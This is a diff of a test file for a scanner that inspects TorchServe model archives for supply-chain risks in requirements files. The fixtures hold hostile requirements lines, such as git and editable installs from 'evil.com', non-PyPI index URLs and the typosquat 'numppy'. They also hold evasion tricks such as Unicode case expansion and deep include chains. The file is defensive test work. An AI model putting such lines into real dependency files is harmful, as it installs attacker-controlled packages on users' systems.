@@ -3935,6 +3935,11 @@ def test_scan_flags_non_pypi_requirements_concatenated_short_index_option_as_cri
     )
 
 
+def test_scan_keeps_findings_for_case_expanding_short_index_option(tmp_path: Path) -> None:
+    # Lowercasing U+0130 expands to two code points. Match the option before splitting the original token.
+    _assert_critical_requirements(tmp_path, "-\u0130=https://example.invalid/simple\n".encode(), "index_unicode.mar")
+
+
 def test_scan_flags_editable_git_requirements_as_warning(tmp_path: Path) -> None:
     _assert_editable_git_warning(
         tmp_path, (b"-e git+https://evil.com/repo#egg=evilpkg\n"), ("requirements_editable_git.mar")
@@ -3993,6 +3998,25 @@ def test_scan_flags_remote_find_links_equals_and_short_forms_as_warning(tmp_path
 
 def test_scan_accepts_clean_requirements_txt(tmp_path: Path) -> None:
     _assert_clean_requirements(tmp_path, (b"numpy==1.26.4\ntorch==2.2.2\n"), ("requirements_clean.mar"))
+
+
+def test_deep_requirements_preserve_include_order_and_collisions(tmp_path: Path) -> None:
+    entries = {
+        "handler.py": b"def handle(data, context): return data",
+        "weights.bin": b"weights",
+        "requirements.txt": b"-r0.txt\nnumppy",
+        **{f"{i}.txt": f"-r{i + 1}.txt".encode() for i in range(1024)},
+        "1024.txt": b"-r requirements.txt\n--index-url https://example.invalid",
+        "./1024.txt": b"-e ./local",
+    }
+    result = TorchServeMarScanner().scan(str(_create_standard_mar_archive(tmp_path, entries)))
+    (check,) = _failed_checks(result, "TorchServe Requirements Supply Chain Analysis")
+    assert check.severity == IssueSeverity.CRITICAL
+    assert [finding["reason"] for finding in check.details["findings"]] == [
+        "non_pypi_index_url",
+        "editable_install",
+        "typosquatting_pattern",
+    ]
 
 
 def test_scan_flags_colliding_requirements_txt_member_even_when_benign_alias_is_last(tmp_path: Path) -> None:
@@ -4129,7 +4153,10 @@ def test_scan_flags_colliding_local_requirements_include_even_when_benign_alias_
     )
 
 
-def test_scan_follows_local_requirements_include_beyond_entry_processing_cap(tmp_path: Path) -> None:
+@pytest.mark.parametrize("limit", ["entries", "bytes"])
+def test_requirements_includes_respect_archive_limits(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, limit: str
+) -> None:
     mar_path = _create_standard_mar_archive(
         tmp_path,
         entries=[
@@ -4138,20 +4165,67 @@ def test_scan_follows_local_requirements_include_beyond_entry_processing_cap(tmp
             ("requirements.txt", b"-r extra.txt\n"),
             ("extra.txt", b"git+https://evil.com/repo#egg=evilpkg\n"),
         ],
-        filename="requirements_include_after_entry_cap.mar",
     )
+    with zipfile.ZipFile(mar_path) as archive:
+        members = archive.infolist()
+    if limit == "entries":
+        option, cap, reason = "max_mar_entries", len(members), "torchserve_mar_entry_limit"
+    else:
+        option = "max_mar_uncompressed_bytes"
+        cap = sum(member.file_size for member in members)
+        reason = "torchserve_mar_uncompressed_budget"
 
-    result = TorchServeMarScanner(config={"max_mar_entries": 4}).scan(str(mar_path))
+    scanner = TorchServeMarScanner(config={option: cap - 1})
+    reads = _count_matching_member_reads(monkeypatch, scanner, lambda name: name.endswith(".txt"))
+    limited = scanner.scan(str(mar_path))
+    assert reads == [1]
+    assert not limited.success
+    assert reason in limited.metadata["scan_outcome_reasons"]
+    assert not _checks_named(limited, "TorchServe Requirements Supply Chain Analysis")
+    assert _failed_checks(limited, "TorchServe Requirements Supply Chain Coverage")
+    _scan_incomplete_mar(mar_path, reason, **{option: cap - 1})
 
-    entry_limit_failures = _failed_checks(result, "TorchServe MAR Entry Limit")
+    result = TorchServeMarScanner(config={option: cap}).scan(str(mar_path))
     requirements_failures = _failed_checks(result, "TorchServe Requirements Supply Chain Analysis")
-
-    assert len(entry_limit_failures) == 1
     assert len(requirements_failures) == 1
     assert any(
         finding["reason"] == "git_install" and finding["requirements_file"] == "extra.txt"
         for finding in requirements_failures[0].details.get("findings", [])
     )
+
+
+def test_requirements_share_reads_and_preserve_prior_findings_at_the_limit(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    path = _create_standard_mar_archive(
+        tmp_path,
+        {
+            "handler.py": _handler("return data"),
+            "weights.bin": b"weights",
+            "requirements.txt": b"-r deps.txt\n-r late.txt\nnumppy",
+            "./requirements.txt": b"-r deps.txt\n-e ./local\n-r late.txt",
+            "deps.txt": b"\r--index-url https://example.invalid",
+            "late.txt": b"-f https://example.invalid",
+        },
+    )
+    scanner = TorchServeMarScanner({"max_mar_entries": 6})
+    reads = _count_matching_member_reads(monkeypatch, scanner, lambda name: name.endswith(".txt"))
+    result = scanner.scan(str(path))
+    assert reads == [3]
+    assert "torchserve_mar_entry_limit" in result.metadata["scan_outcome_reasons"]
+    assert len(_failed_checks(result, "TorchServe Requirements Supply Chain Coverage")) == 2
+    failures = _failed_checks(result, "TorchServe Requirements Supply Chain Analysis")
+    assert failures[0].severity == IssueSeverity.CRITICAL
+    assert [(item["reason"], item["line"]) for check in failures for item in check.details["findings"]] == [
+        ("non_pypi_index_url", 2),
+        ("typosquatting_pattern", 3),
+        ("editable_install", 2),
+    ]
+
+
+def test_requirements_line_iteration_preserves_text_and_boundaries() -> None:
+    raw = b"\r\nnumppy\ra\nb\vc\fd\x1ce\x1df\x1eg\xc2\x85h\xe2\x80\xa8i\xe2\x80\xa9j\xff\n"
+    assert list(TorchServeMarScanner._requirements_lines(raw)) == raw.decode(errors="replace").splitlines()
 
 
 def test_scan_accepts_clean_colliding_local_requirements_include_aliases(tmp_path: Path) -> None:
